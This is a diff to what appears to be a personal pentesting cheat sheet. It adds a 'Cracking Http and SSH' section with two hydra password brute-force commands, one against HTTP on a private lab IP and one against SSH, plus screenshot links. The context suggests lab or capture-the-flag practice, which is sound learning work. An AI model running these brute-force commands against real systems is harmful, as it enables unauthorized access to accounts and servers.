@@ -35,3 +35,23 @@ to count items in a list
 ```bash
 wc -l <file>
 ```
+
+### Cracking Http and SSH
+
+
+
+HTTP: `hydra -l pippin -P pippin.mangled.txt -s 80 -f 10.0.5.21 http-get /secret/`
+
+![image](https://user-images.githubusercontent.com/36571775/155587686-3a625283-2198-494b-b9b1-914a4aba48c9.png)
+
+SSH: `sudo hydra -l fist.last -P <pwlist> -s 22 -f <ip> ssh`
+
+![image](https://user-images.githubusercontent.com/36571775/155588224-68fb7407-c258-46b6-b05c-31b97de34ec5.png)
+
+
+
+
+
+
+
+
